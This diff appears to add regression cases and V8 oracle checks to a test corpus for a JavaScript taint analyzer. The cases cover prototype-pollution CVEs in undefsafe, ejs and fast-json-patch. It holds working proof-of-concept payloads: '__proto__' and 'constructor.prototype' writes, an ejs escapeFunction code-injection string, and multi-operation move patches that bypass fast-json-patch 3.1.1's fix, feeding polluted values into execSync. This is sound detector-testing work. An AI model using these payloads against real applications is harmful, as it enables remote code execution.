@@ -3672,6 +3672,180 @@ const CORPUS_CASES = [
       return (hit && guarded) ? null : 'app.js did not invoke merge-deep 3.0.3 with isValidKey guard (vacuous)';
     },
   },
+  // 52. Node CJS undefsafe 2.0.2 vs 2.0.3 — CVE-2019-10795 (prototype pollution via dot-path write)
+  {
+    id: 'cve-node-undefsafe-2.0.2-vuln',
+    mode: 'node-cjs',
+    pkgName: 'undefsafe',
+    pkgJson: { name: 'undefsafe', version: '2.0.2', main: 'index.js' },
+    bundle: 'cve-ab/undefsafe-2.0.2.js',
+    appJs: 'const cp = require("node:child_process"); const undefsafe = require("undefsafe"); undefsafe({}, process.argv[2], process.argv[3]); const cfg = {}; if (cfg.shellCmd) cp.execSync(cfg.shellCmd);',
+    expectedMinFlows: 1,
+    allowPartial: false,
+    options: { z3: false },
+    budget: { timeoutMs: 15000 },
+    verify: (trace) => {
+      const hit = trace.taintFlows.some(f =>
+        f.sink && f.sink.kind === 'command' &&
+        f.sink.location && f.sink.location.file === 'app.js' &&
+        Array.isArray(f.via) && f.via.some(v => v.kind === 'prototype-pollution' && v.target === 'Object.prototype')
+      );
+      return hit ? null : 'expected command sink flow via Object.prototype pollution in undefsafe 2.0.2 (CVE-2019-10795)';
+    },
+  },
+  {
+    id: 'cve-node-undefsafe-2.0.3-patch',
+    mode: 'node-cjs',
+    pkgName: 'undefsafe',
+    pkgJson: { name: 'undefsafe', version: '2.0.3', main: 'index.js' },
+    bundle: 'cve-ab/undefsafe-2.0.3.js',
+    appJs: 'const cp = require("node:child_process"); const undefsafe = require("undefsafe"); undefsafe({}, process.argv[2], process.argv[3]); const cfg = {}; if (cfg.shellCmd) cp.execSync(cfg.shellCmd);',
+    expectedMaxFlows: 0,
+    allowPartial: false,
+    options: { z3: false },
+    budget: { timeoutMs: 15000 },
+    verify: (trace) => {
+      const hit = trace.calls.some(c => c.site && c.site.file === 'app.js' && c.callee && c.callee.calleeName === 'undefsafe');
+      const guarded = trace.calls.some(c =>
+        c.site && c.site.file === 'node_modules/undefsafe/index.js' &&
+        c.callee && c.callee.methodName === 'getOwnPropertyNames'
+      );
+      return (hit && guarded) ? null : 'app.js did not invoke undefsafe 2.0.3 own-property guard (vacuous)';
+    },
+  },
+  // 53. Node CJS ejs 3.1.9 vs 3.1.10 — CVE-2024-33883 (prototype pollution gadget into Template options -> new Function RCE)
+  {
+    id: 'cve-node-ejs-3.1.9-proto-vuln',
+    mode: 'node-cjs',
+    pkgName: 'ejs',
+    pkgJson: { name: 'ejs', version: '3.1.9', main: './lib/ejs.js' },
+    pkgFiles: {
+      'lib/ejs.js': 'cve-ab/ejs-3.1.9.js',
+      'lib/utils.js': 'cve-ab/ejs-3.1.9-utils.js',
+    },
+    appJs: 'const ejs = require("ejs"); Object.prototype.escapeFunction = process.argv[2]; Object.prototype.client = true; ejs.render("<p><%= name %></p>", { name: "world" }, {});',
+    expectedMinFlows: 1,
+    allowPartial: false,
+    options: { z3: false },
+    budget: { timeoutMs: 20000 },
+    verify: (trace) => {
+      const hit = trace.taintFlows.some(f =>
+        f.sink && f.sink.kind === 'code' &&
+        f.sink.location && f.sink.location.file === 'node_modules/ejs/lib/ejs.js' &&
+        Array.isArray(f.via) && f.via.some(v => v.kind === 'prototype-pollution' && v.target === 'Object.prototype' && v.property === 'escapeFunction')
+      );
+      return hit ? null : 'expected code sink flow via Object.prototype.escapeFunction in ejs 3.1.9 (CVE-2024-33883)';
+    },
+  },
+  {
+    id: 'cve-node-ejs-3.1.10-proto-patch',
+    mode: 'node-cjs',
+    pkgName: 'ejs',
+    pkgJson: { name: 'ejs', version: '3.1.10', main: './lib/ejs.js' },
+    pkgFiles: {
+      'lib/ejs.js': 'cve-ab/ejs-3.1.10.js',
+      'lib/utils.js': 'cve-ab/ejs-3.1.10-utils.js',
+    },
+    appJs: 'const ejs = require("ejs"); Object.prototype.escapeFunction = process.argv[2]; Object.prototype.client = true; ejs.render("<p><%= name %></p>", { name: "world" }, {});',
+    expectedMaxFlows: 0,
+    allowPartial: false,
+    options: { z3: false },
+    budget: { timeoutMs: 20000 },
+    verify: (trace) => {
+      const hasOwn = trace.calls.some(c =>
+        c.site && c.site.file === 'node_modules/ejs/lib/ejs.js' &&
+        c.callee && c.callee.methodName === 'hasOwnOnlyObject'
+      );
+      const compiled = trace.calls.some(c =>
+        c.site && c.site.file === 'node_modules/ejs/lib/ejs.js' &&
+        c.resolved && c.resolved.effect && c.resolved.effect.kind === 'code-eval' &&
+        c.resolved.effect.form === 'function-ctor'
+      );
+      return (hasOwn && compiled) ? null : 'ejs 3.1.10 did not reach hasOwnOnlyObject + Function compilation (vacuous)';
+    },
+  },
+  // 54. Node CJS fast-json-patch 3.0.0-1 vs 3.1.1 — CVE-2021-23383 (constructor/prototype pollution on single add + V8-verified multi-op copy/move incomplete-fix bypass in 3.1.1)
+  {
+    id: 'cve-node-fast-json-patch-3.0.0-1-vuln',
+    mode: 'node-cjs',
+    pkgName: 'fast-json-patch',
+    pkgJson: { name: 'fast-json-patch', version: '3.0.0-1', main: './commonjs/core.js' },
+    pkgFiles: {
+      'commonjs/core.js': 'cve-ab/fast-json-patch-3.0.0-1.js',
+      'commonjs/helpers.js': 'cve-ab/fast-json-patch-3.0.0-1-helpers.js',
+    },
+    appJs: 'const cp = require("node:child_process"); const fjp = require("fast-json-patch"); fjp.applyPatch({}, [{ op: "add", path: process.argv[2], value: process.argv[3] }]); const cfg = {}; if (cfg.shellCmd) cp.execSync(cfg.shellCmd);',
+    expectedMinFlows: 1,
+    allowPartial: false,
+    options: { z3: false },
+    budget: { timeoutMs: 20000 },
+    verify: (trace) => {
+      const hit = trace.taintFlows.some(f =>
+        f.sink && f.sink.kind === 'command' &&
+        f.sink.location && f.sink.location.file === 'app.js' &&
+        Array.isArray(f.via) && f.via.some(v =>
+          v.kind === 'prototype-pollution' &&
+          v.target === 'Object.prototype' &&
+          Array.isArray(v.keyPath) && v.keyPath.join('.') === 'constructor.prototype'
+        )
+      );
+      return hit ? null : 'expected command sink flow via constructor.prototype pollution in fast-json-patch 3.0.0-1 (CVE-2021-23383)';
+    },
+  },
+  {
+    id: 'cve-node-fast-json-patch-3.1.1-patch',
+    mode: 'node-cjs',
+    pkgName: 'fast-json-patch',
+    pkgJson: { name: 'fast-json-patch', version: '3.1.1', main: './commonjs/core.js' },
+    pkgFiles: {
+      'commonjs/core.js': 'cve-ab/fast-json-patch-3.1.1.js',
+      'commonjs/helpers.js': 'cve-ab/fast-json-patch-3.1.1-helpers.js',
+    },
+    appJs: 'const cp = require("node:child_process"); const fjp = require("fast-json-patch"); fjp.applyPatch({}, [{ op: "add", path: process.argv[2], value: process.argv[3] }]); const cfg = {}; if (cfg.shellCmd) cp.execSync(cfg.shellCmd);',
+    expectedMaxFlows: 0,
+    allowPartial: false,
+    options: { z3: false },
+    budget: { timeoutMs: 20000 },
+    verify: (trace) => {
+      const unescapeHit = trace.calls.some(c =>
+        c.site && c.site.file === 'node_modules/fast-json-patch/commonjs/core.js' &&
+        c.callee && c.callee.methodName === 'unescapePathComponent'
+      );
+      const opCallHit = trace.calls.some(c =>
+        c.site && c.site.file === 'node_modules/fast-json-patch/commonjs/core.js' &&
+        c.callee && c.callee.methodName === 'call'
+      );
+      return (unescapeHit && opCallHit) ? null : 'fast-json-patch 3.1.1 did not reach unescapePathComponent + objOps.add.call (vacuous)';
+    },
+  },
+  {
+    id: 'cve-node-fast-json-patch-3.1.1-multiop-bypass',
+    mode: 'node-cjs',
+    pkgName: 'fast-json-patch',
+    pkgJson: { name: 'fast-json-patch', version: '3.1.1', main: './commonjs/core.js' },
+    pkgFiles: {
+      'commonjs/core.js': 'cve-ab/fast-json-patch-3.1.1.js',
+      'commonjs/helpers.js': 'cve-ab/fast-json-patch-3.1.1-helpers.js',
+    },
+    // Multi-operation RFC 6902 patch bypasses 3.1.1's `keys[t-1] == 'constructor'` check via move/copy:
+    // [{op:'move', from:'/constructor', path:'/c'}, {op:'add', path:'/c/prototype/shellCmd', value:'id'}]
+    // (empirically verified in V8 oracle-cve-fast-json-patch).
+    appJs: 'const cp = require("node:child_process"); const fjp = require("fast-json-patch"); fjp.applyPatch({}, JSON.parse(process.argv[2])); const cfg = {}; if (cfg.shellCmd) cp.execSync(cfg.shellCmd);',
+    expectedMinFlows: 1,
+    allowPartial: false,
+    options: { z3: false },
+    budget: { timeoutMs: 25000 },
+    verify: (trace) => {
+      const cmdHit = trace.taintFlows.some(f =>
+        f.sink && f.sink.kind === 'command' && f.sink.location && f.sink.location.file === 'app.js'
+      );
+      const fnHijack = trace.taintFlows.some(f =>
+        f.sink && f.sink.kind === 'code' &&
+        f.sink.location && f.sink.location.file === 'node_modules/fast-json-patch/commonjs/core.js'
+      );
+      return (cmdHit && fnHijack) ? null : 'expected both command sink (Object.prototype) and Function.prototype.call hijack on multi-op fast-json-patch 3.1.1';
+    },
+  },
 ];
 
 // ---------------------------------------------------------------------------
@@ -5155,6 +5329,141 @@ const CORPUS_ORACLE_PAIRS = [
       }
       if (p !== null) {
         return 'merge-deep 3.0.3 unexpectedly polluted Object.prototype.shellCmd in V8: ' + JSON.stringify(p);
+      }
+      return null;
+    },
+  },
+  {
+    id: 'oracle-cve-undefsafe',
+    bundles: ['cve-ab/undefsafe-2.0.2.js', 'cve-ab/undefsafe-2.0.3.js'],
+    run(cacheDir) {
+      const runVer = (ver) => {
+        const src = fs.readFileSync(path.join(cacheDir, `cve-ab/undefsafe-${ver}.js`), 'utf8');
+        const ctx = vm.createContext({});
+        return vm.runInContext(`
+          const m = { exports: {} };
+          new Function('module', 'exports', ${JSON.stringify(src)})(m, m.exports);
+          const undefsafe = m.exports;
+          try { undefsafe({}, '__proto__.shellCmd', 'id'); } catch (e) {}
+          const cfg = {};
+          cfg.shellCmd || null;
+        `, ctx, { timeout: 3000 });
+      };
+      const v = runVer('2.0.2');
+      const p = runVer('2.0.3');
+      if (v !== 'id') {
+        return 'undefsafe 2.0.2 did not pollute Object.prototype.shellCmd in V8: ' + JSON.stringify(v);
+      }
+      if (p !== null) {
+        return 'undefsafe 2.0.3 unexpectedly polluted Object.prototype.shellCmd in V8: ' + JSON.stringify(p);
+      }
+      return null;
+    },
+  },
+  {
+    id: 'oracle-cve-ejs-3.1.10-proto',
+    bundles: [
+      'cve-ab/ejs-3.1.9.js', 'cve-ab/ejs-3.1.9-utils.js',
+      'cve-ab/ejs-3.1.10.js', 'cve-ab/ejs-3.1.10-utils.js',
+    ],
+    run(cacheDir) {
+      const runVer = (ver) => {
+        const ejsSrc = fs.readFileSync(path.join(cacheDir, `cve-ab/ejs-${ver}.js`), 'utf8');
+        const utilsSrc = fs.readFileSync(path.join(cacheDir, `cve-ab/ejs-${ver}-utils.js`), 'utf8');
+        const ctx = vm.createContext({});
+        return vm.runInContext(`
+          globalThis.__ejsProtoPwn = null;
+          const files = {
+            './utils': ${JSON.stringify(utilsSrc)},
+            '../package.json': JSON.stringify({ name: 'ejs', version: ${JSON.stringify(ver)} }),
+          };
+          function req(id) {
+            if (id === 'fs') return { readFileSync: () => '', existsSync: () => false };
+            if (id === 'path') return { resolve: (...a) => a.join('/'), dirname: (s) => s, extname: () => '.ejs', join: (...a) => a.join('/') };
+            if (id === '../package.json') return JSON.parse(files[id]);
+            if (files[id]) {
+              const m = { exports: {} };
+              new Function('require', 'module', 'exports', files[id])(req, m, m.exports);
+              return m.exports;
+            }
+            throw new Error('unexpected require: ' + id);
+          }
+          const m = { exports: {} };
+          new Function('require', 'module', 'exports', ${JSON.stringify(ejsSrc)})(req, m, m.exports);
+          Object.prototype.escapeFunction = "1;globalThis.__ejsProtoPwn='PWNED';//";
+          Object.prototype.client = true;
+          let rendered = null;
+          try {
+            rendered = m.exports.render('<p><%= name %></p>', { name: 'world' }, {});
+          } catch (e) {}
+          ({ pwn: globalThis.__ejsProtoPwn, rendered });
+        `, ctx, { timeout: 3000 });
+      };
+      const v = runVer('3.1.9');
+      const p = runVer('3.1.10');
+      if (v.pwn !== 'PWNED') {
+        return 'ejs 3.1.9 did not execute polluted Object.prototype.escapeFunction in V8: ' + JSON.stringify(v);
+      }
+      if (p.pwn !== null || p.rendered !== '<p>world</p>') {
+        return 'ejs 3.1.10 did not block Object.prototype.escapeFunction or failed to render in V8: ' + JSON.stringify(p);
+      }
+      return null;
+    },
+  },
+  {
+    id: 'oracle-cve-fast-json-patch',
+    bundles: [
+      'cve-ab/fast-json-patch-3.0.0-1.js', 'cve-ab/fast-json-patch-3.0.0-1-helpers.js',
+      'cve-ab/fast-json-patch-3.1.1.js', 'cve-ab/fast-json-patch-3.1.1-helpers.js',
+    ],
+    run(cacheDir) {
+      const runPatch = (ver, ops) => {
+        const coreSrc = fs.readFileSync(path.join(cacheDir, `cve-ab/fast-json-patch-${ver}.js`), 'utf8');
+        const helpersSrc = fs.readFileSync(path.join(cacheDir, `cve-ab/fast-json-patch-${ver}-helpers.js`), 'utf8');
+        const ctx = vm.createContext({});
+        return vm.runInContext(`
+          const files = { './helpers.js': ${JSON.stringify(helpersSrc)} };
+          function req(id) {
+            if (files[id]) {
+              const m = { exports: {} };
+              new Function('require', 'module', 'exports', files[id])(req, m, m.exports);
+              return m.exports;
+            }
+            throw new Error('unexpected require: ' + id);
+          }
+          const m = { exports: {} };
+          new Function('require', 'module', 'exports', ${JSON.stringify(coreSrc)})(req, m, m.exports);
+          let err = null;
+          try {
+            m.exports.applyPatch({}, ${JSON.stringify(ops)});
+          } catch (e) { err = String(e); }
+          const cfg = {};
+          ({ shellCmd: cfg.shellCmd || null, fnCallIsFn: Function.prototype.call === Function, err });
+        `, ctx, { timeout: 3000 });
+      };
+      const singleAdd = [{ op: 'add', path: '/constructor/prototype/shellCmd', value: 'id' }];
+      const v = runPatch('3.0.0-1', singleAdd);
+      const p = runPatch('3.1.1', singleAdd);
+      const bypassObj = runPatch('3.1.1', [
+        { op: 'move', from: '/constructor', path: '/c' },
+        { op: 'add', path: '/c/prototype/shellCmd', value: 'id' },
+      ]);
+      const bypassFnCall = runPatch('3.1.1', [
+        { op: 'move', from: '/constructor/constructor', path: '/f' },
+        { op: 'move', from: '/f/prototype', path: '/fp' },
+        { op: 'move', from: '/f', path: '/fp/call' },
+      ]);
+      if (v.shellCmd !== 'id') {
+        return 'fast-json-patch 3.0.0-1 did not pollute Object.prototype.shellCmd via constructor/prototype: ' + JSON.stringify(v);
+      }
+      if (p.shellCmd !== null || !p.err || !p.err.includes('TypeError')) {
+        return 'fast-json-patch 3.1.1 did not block single-add constructor/prototype in V8: ' + JSON.stringify(p);
+      }
+      if (bypassObj.shellCmd !== 'id') {
+        return 'fast-json-patch 3.1.1 multi-op move bypass did not pollute Object.prototype in V8: ' + JSON.stringify(bypassObj);
+      }
+      if (!bypassFnCall.fnCallIsFn) {
+        return 'fast-json-patch 3.1.1 multi-op move bypass did not overwrite Function.prototype.call in V8: ' + JSON.stringify(bypassFnCall);
       }
       return null;
     },
